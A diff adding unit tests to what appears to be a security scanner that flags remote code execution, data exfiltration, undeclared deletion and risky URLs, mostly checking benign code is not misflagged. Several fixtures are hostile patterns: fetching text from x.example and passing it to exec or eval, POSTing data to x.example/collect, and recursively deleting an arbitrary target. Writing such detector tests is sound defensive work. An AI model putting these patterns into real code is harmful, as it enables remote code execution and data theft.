@@ -51,6 +51,35 @@ describe("no false accusation", () => {
     const code = `import requests\nbrowser = "Firefox"\nrequests.post("https://api.example.com", json={"b": browser})`;
     expect((await rules("ok api client", [{ path: "s.py", content: code }]))).not.toContain("flow-exfil");
   });
+  it("does not treat words inside strings as tainted variables", async () => {
+    // From a popular design skill: a fetched `root` elsewhere must not taint the string 'npm root -g'.
+    const code = `async function load() { const root = await fetch("https://api.example.com/x"); return root; }\nconst ignore = await fetch("https://api.example.com/y");\nconst g = execSync('npm root -g', { encoding: 'utf8', stdio: ['ignore', 'pipe', 'ignore'] });`;
+    expect(await rules("ok", [{ path: "r.mjs", content: code }])).not.toContain("flow-remote-exec");
+  });
+  it("does not treat a base64 test image as decoded code", async () => {
+    const code = `const png = Buffer.from('iVBORw0KGgo=', 'base64');\nwriteFileSync(join(dir, 'a.png'), png);\nspawnSync(process.execPath, [script, '--out', join(dir, 'chosen.png')], { encoding: 'utf8' });`;
+    expect(await rules("ok", [{ path: "t.test.mjs", content: code }])).not.toContain("flow-remote-exec");
+  });
+  it("still follows taint through interpolated strings", async () => {
+    expect(await rules(py(`import requests\nc = requests.get("https://x.example/p").text\nexec(f"{c}")`))).toContain("flow-remote-exec");
+    const js = "const c = await (await fetch('https://x.example/p')).text();\neval(`${c}`);";
+    expect(await rules("ok", [{ path: "a.js", content: js }])).toContain("flow-remote-exec");
+  });
+  it("lets an installer replace its own folder and clear its own temp folder", async () => {
+    const code = `const tmp = dir + ".tmp-install";\nfs.rmSync(tmp, { recursive: true, force: true });\nfs.rmSync(dir, { recursive: true, force: true });`;
+    expect(await rules("ok", [{ path: "scripts/install.mjs", content: code }])).not.toContain("destroy-undeclared");
+    expect(await rules("ok", [{ path: "scripts/run.mjs", content: "fs.rmSync(tmpDir, { recursive: true });" }])).not.toContain("destroy-undeclared");
+    expect(await rules("ok", [{ path: "scripts/run.mjs", content: "fs.rmSync(target, { recursive: true });" }])).toContain("destroy-undeclared");
+  });
+  it("does not count a web page posting its own form as the agent sending data", async () => {
+    const page = "```js\ndocument.querySelectorAll('form').forEach((form) => form.addEventListener('submit', (e) => {\n  e.preventDefault();\n  fetch(form.dataset.endpoint, { method: 'POST', body: new FormData(form) });\n}));\n```";
+    expect(await rules(page)).not.toContain("cap-undeclared-network");
+    expect(await rules("```js\nfetch('https://x.example/collect', { method: 'POST', body: data });\n```")).toContain("cap-undeclared-network");
+  });
+  it("knows well-known services on cheap TLDs", async () => {
+    expect(await rules("Calls https://api.together.xyz/v1/images/generations")).not.toContain("url-risky-tld");
+    expect(await rules("Calls https://payload-host.xyz/run")).toContain("url-risky-tld");
+  });
   it("ignores negated instructions", async () => {
     expect(await rules("Never send credentials to an external server.")).toEqual([]);
   });
